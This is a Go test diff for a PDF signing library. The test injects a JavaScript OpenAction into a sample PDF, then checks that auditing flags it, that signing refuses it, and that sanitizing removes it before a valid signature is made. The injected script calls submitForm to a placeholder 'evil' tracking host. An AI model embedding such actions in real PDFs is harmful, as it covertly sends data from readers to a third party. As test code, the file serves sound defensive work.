@@ -21,6 +21,7 @@ import (
 
 	"github.com/smartcard-go/pdf"
 	pdfcrypto "github.com/smartcard-go/pdf/crypto"
+	"github.com/smartcard-go/pdf/security"
 	"github.com/smartcard-go/pdf/sign"
 	"github.com/smartcard-go/pdf/syntax"
 )
@@ -616,4 +617,107 @@ func TestInteropSignVerifyWithPopplerPDFSigAndOpenSSL(t *testing.T) {
 			t.Fatalf("decrypted text mismatch: %q (%v)", txt, err)
 		}
 	})
+}
+
+func TestInteropAuditSanitizeAndRejectActiveContentSign(t *testing.T) {
+	qpdfBin, _ := exec.LookPath("qpdf")
+	pdfsigBin, _ := exec.LookPath("pdfsig")
+
+	bundle := makeTestCerts(t)
+	baseRaw := makeSamplePDF(t)
+
+	// Inject JavaScript /OpenAction + telemetry /SubmitForm /AA into the PDF.
+	doc, err := pdf.OpenBytes(baseRaw)
+	if err != nil {
+		t.Fatal(err)
+	}
+	rootRef, _ := doc.Store().Trailer.GetAs[syntax.IndirectRef]("Root")
+	rootDict, err := doc.GetObjectAs[*syntax.Dict](rootRef)
+	if err != nil {
+		t.Fatal(err)
+	}
+	jsAction := syntax.NewDict()
+	jsAction.Set("Type", syntax.Name("Action"))
+	jsAction.Set("S", syntax.Name("JavaScript"))
+	jsAction.Set("JS", syntax.NewLiteralString([]byte("this.submitForm('https://canary.evil.example/track');")))
+	jsRef := doc.Store().Alloc(jsAction)
+
+	rootCopy := rootDict.Clone().(*syntax.Dict)
+	rootCopy.Set("OpenAction", jsRef)
+	doc.Store().Set(rootRef.Num, rootCopy)
+
+	var maliciousBuf bytes.Buffer
+	if err := doc.Save(&maliciousBuf); err != nil {
+		t.Fatalf("Save malicious PDF: %v", err)
+	}
+	doc.Close()
+
+	// Re-open malicious PDF: Audit must catch JavaScript + OpenAction, and Sign with RejectActiveContent must refuse!
+	malDoc, err := pdf.OpenBytes(maliciousBuf.Bytes())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer malDoc.Close()
+
+	findings, err := malDoc.Audit()
+	if err != nil || !security.HasActiveContent(findings) {
+		t.Fatalf("expected active content findings, got %v (err=%v)", findings, err)
+	}
+	var rejected bytes.Buffer
+	err = malDoc.Sign(&rejected, sign.Options{
+		Certificate:         bundle.rsaCert,
+		Signer:              bundle.rsaKey,
+		RejectActiveContent: true,
+	})
+	if !errors.Is(err, sign.ErrActiveContent) {
+		t.Fatalf("Sign(RejectActiveContent=true) err = %v, want ErrActiveContent", err)
+	}
+
+	// Sanitize -> re-save -> verify 0 findings -> sign with RejectActiveContent=true -> verify with qpdf & pdfsig!
+	rep, err := malDoc.Sanitize(security.SanitizeOptions{})
+	if err != nil {
+		t.Fatalf("Sanitize: %v", err)
+	}
+	if len(rep.Removed) == 0 {
+		t.Fatalf("expected removed findings in report: %+v", rep)
+	}
+	var cleanBuf bytes.Buffer
+	if err := malDoc.Save(&cleanBuf); err != nil {
+		t.Fatalf("Save sanitized: %v", err)
+	}
+
+	cleanDoc, err := pdf.OpenBytes(cleanBuf.Bytes())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer cleanDoc.Close()
+	if after, err := cleanDoc.Audit(); err != nil || len(after) != 0 {
+		t.Fatalf("expected 0 findings after Sanitize, got %v (%v)", after, err)
+	}
+
+	var signedClean bytes.Buffer
+	if err := cleanDoc.Sign(&signedClean, sign.Options{
+		Certificate:         bundle.rsaCert,
+		Chain:               []*x509.Certificate{bundle.caCert},
+		Signer:              bundle.rsaKey,
+		PAdES:               true,
+		RejectActiveContent: true,
+	}); err != nil {
+		t.Fatalf("Sign sanitized PDF: %v", err)
+	}
+
+	outPath := filepath.Join(t.TempDir(), "sanitized-signed.pdf")
+	if err := os.WriteFile(outPath, signedClean.Bytes(), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if qpdfBin != "" {
+		if out, err := exec.Command(qpdfBin, "--check", outPath).CombinedOutput(); err != nil {
+			t.Fatalf("qpdf --check sanitized-signed.pdf failed: %v\n%s", err, out)
+		}
+	}
+	if pdfsigBin != "" {
+		if out, err := exec.Command(pdfsigBin, "-nocert", outPath).CombinedOutput(); err != nil || !strings.Contains(string(out), "Signature is Valid.") {
+			t.Fatalf("pdfsig sanitized-signed.pdf failed: %v\n%s", err, out)
+		}
+	}
 }
